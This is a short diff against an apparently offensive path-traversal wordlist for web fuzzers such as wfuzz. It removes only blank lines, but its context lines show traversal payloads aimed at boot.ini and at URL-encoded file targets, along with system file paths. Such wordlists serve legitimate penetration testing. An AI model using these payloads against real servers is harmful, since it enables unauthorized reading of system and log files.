@@ -1110,7 +1110,6 @@ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 # 847 attack vectors, 8 levels of recursion (Unix-like, Windows)
 # Usage: replace boot.ini with the absolute URI of a local resource, then use 
 # your favourite web application fuzzer (e.g. wfuzz)
-
 ../boot.ini
 ../../boot.ini
 ../../../boot.ini
@@ -27174,7 +27173,6 @@ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 /\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f
 /\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f
 /\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f\..%2f{FILE}
-   
 71
 /Library/WebServer/Documents/index.html
 /private/var/log/appstore.log
